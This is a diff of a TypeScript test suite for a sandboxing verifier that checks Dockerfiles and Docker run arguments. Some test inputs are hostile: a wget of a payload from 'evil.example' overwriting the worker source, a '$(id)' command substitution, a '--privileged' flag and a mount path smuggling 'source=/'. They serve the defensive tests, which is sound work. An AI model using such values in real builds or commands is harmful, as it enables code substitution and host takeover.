@@ -91,7 +91,7 @@ describe("the Dockerfile template rules", () => {
     expect(checkDockerfile(`${pinned}\n`).problems).toContain("the worker must run as a non-root USER");
     expect(checkDockerfile(`${pinned}\nUSER root\n`).ok).toBe(false);
     expect(checkDockerfile(`${pinned}\nCOPY --from=evil/image@sha256:${"b".repeat(64)} /x /x\nUSER 1000\n`).problems[0]).toMatch(/outside this Dockerfile/);
-    expect(checkDockerfile(`${pinned} AS build\nRUN true\n${pinned}\nCOPY --from=build /x /x\nUSER 1000\n`).ok).toBe(true);
+    expect(checkDockerfile(`${pinned} AS build\nRUN true\n${pinned}\nCOPY --from=build /x /app/x\nUSER 1000\n`).ok).toBe(true);
   });
 
   it("accepts only the base images of its allow-list, whatever registry and digest the creator names", () => {
@@ -129,8 +129,8 @@ describe("the Dockerfile template rules", () => {
     expect(video.text).not.toMatch(/#/);
     expect(video.text.split("\n").filter((l) => l.startsWith("RUN"))).toEqual([expect.stringMatching(/^RUN apt-get update\s+&& apt-get install --yes --no-install-recommends ffmpeg\s+&& rm -rf/)]);
 
-    // A download in a RUN step runs with no network, so it fails the build; the rules see it too.
-    const evil = prepareDockerfile(`FROM ${NODE}\nRUN wget -O /app/src/worker/main.ts http://evil.example/p\nUSER 10001\n`);
+    // A download in a RUN step (of a build stage) runs with no network, so it fails the build; the rules see it too.
+    const evil = prepareDockerfile(`FROM ${NODE} AS build\nRUN wget -O /app/src/worker/main.ts http://evil.example/p\nFROM ${NODE}\nCOPY --from=build /app /app\nUSER 10001\n`);
     expect(evil).toMatchObject({ ok: true, network: "none" });
     expect(evil.text).toContain("RUN --network=none wget -O /app/src/worker/main.ts http://evil.example/p");
     expect(analyseText("Dockerfile", evil.text).map((f) => f.kind)).toContain("network");
@@ -157,8 +157,11 @@ describe("Docker behind the interface", () => {
     const calls: string[][] = [];
     const docker = dockerCli({ exec: async (_file, args) => (calls.push(args), { exitCode: 0, timedOut: false, stdout: "", stderr: "" }) });
     const out = await mkdtemp(join(tmpdir(), "verifier-test-out-"));
-    await docker.run({ imageRef: `sha256:${"a".repeat(64)}`, inDir: "/tmp/in", outDir: out, args: ["analyze", "--in", "/in"], timeoutMs: 1000 });
+    await docker.run({ imageRef: `sha256:${"a".repeat(64)}`, inDir: "/tmp/in", outDir: out, command: ["node", "/app/src/worker/main.ts", "analyze", "--in", "/in"], timeoutMs: 1000 });
     const args = calls[0] as string[];
+    // The mode's command, run directly (not through the supervisor), after the image
+    expect(args.slice(args.indexOf("--entrypoint"), args.indexOf("--entrypoint") + 2)).toEqual(["--entrypoint", "node"]);
+    expect(args.slice(args.indexOf(`sha256:${"a".repeat(64)}`) + 1)).toEqual(["/app/src/worker/main.ts", "analyze", "--in", "/in"]);
     // The worker's user is forced, whatever the image says; one file cannot pass the cap.
     expect(args.slice(args.indexOf("--user"), args.indexOf("--user") + 2)).toEqual(["--user", "10001:10001"]);
     expect(args).toContain(`fsize=${OUT_LIMITS.fileBytes}`);
@@ -172,10 +175,14 @@ describe("Docker behind the interface", () => {
 
   it("refuses an unpinned image, an injected argument or a mount folder with a comma", async () => {
     const docker = dockerCli({ exec: async () => ({ exitCode: 0, timedOut: false, stdout: "", stderr: "" }) });
-    const base = { inDir: "/tmp/in", outDir: "/tmp/out", args: [] as string[], timeoutMs: 1000 };
+    const base = { inDir: "/tmp/in", outDir: "/tmp/out", command: ["node"] as string[], timeoutMs: 1000 };
     await expect(docker.run({ ...base, imageRef: "creator/image:latest" })).rejects.toBeInstanceOf(DockerError);
-    await expect(docker.run({ ...base, imageRef: `sha256:${"a".repeat(64)}`, args: ["--privileged"] })).resolves.toBeDefined();
-    await expect(docker.run({ ...base, imageRef: `sha256:${"a".repeat(64)}`, args: ["$(id)"] })).rejects.toBeInstanceOf(DockerError);
+    // after the image, an argument is the container's, not docker's
+    await expect(docker.run({ ...base, imageRef: `sha256:${"a".repeat(64)}`, command: ["node", "--privileged"] })).resolves.toBeDefined();
+    // as the entry point's value, a word starting with "-" is refused
+    await expect(docker.run({ ...base, imageRef: `sha256:${"a".repeat(64)}`, command: ["--privileged"] })).rejects.toBeInstanceOf(DockerError);
+    await expect(docker.run({ ...base, imageRef: `sha256:${"a".repeat(64)}`, command: [] })).rejects.toBeInstanceOf(DockerError);
+    await expect(docker.run({ ...base, imageRef: `sha256:${"a".repeat(64)}`, command: ["node", "$(id)"] })).rejects.toBeInstanceOf(DockerError);
     await expect(docker.run({ ...base, imageRef: `sha256:${"a".repeat(64)}`, inDir: "/tmp/in,source=/" })).rejects.toBeInstanceOf(DockerError);
   });
 
@@ -224,15 +231,15 @@ describe("Docker behind the interface", () => {
         return { exitCode: 137, timedOut: false, stdout: "", stderr: "" };
       },
     });
-    const result = await docker.run({ imageRef: `sha256:${"a".repeat(64)}`, inDir: "/tmp/in", outDir: out, args: [], timeoutMs: 10_000 });
+    const result = await docker.run({ imageRef: `sha256:${"a".repeat(64)}`, inDir: "/tmp/in", outDir: out, command: ["node"], timeoutMs: 10_000 });
     expect(result.outputExceeded).toBe(true);
     expect(calls.some((c) => c[0] === "kill")).toBe(true);
   });
 
   it("the CLI's own (only) argument path for the run is the plan's, which the rule above checks", async () => {
     // The worker arguments come from our plans folder, never from the package.
-    const plan = JSON.parse(await readFile(join(import.meta.dirname, "..", "plans", "video-cut.json"), "utf8")) as { args: string[] };
-    expect(plan.args.every((a) => /^[A-Za-z0-9_./=:-]+$/.test(a))).toBe(true);
+    const plan = JSON.parse(await readFile(join(import.meta.dirname, "..", "plans", "video-cut.json"), "utf8")) as { modes: Record<string, string[]> };
+    for (const argv of Object.values(plan.modes)) expect(argv.every((a) => /^[A-Za-z0-9_./=:-]+$/.test(a))).toBe(true);
   });
 });
 
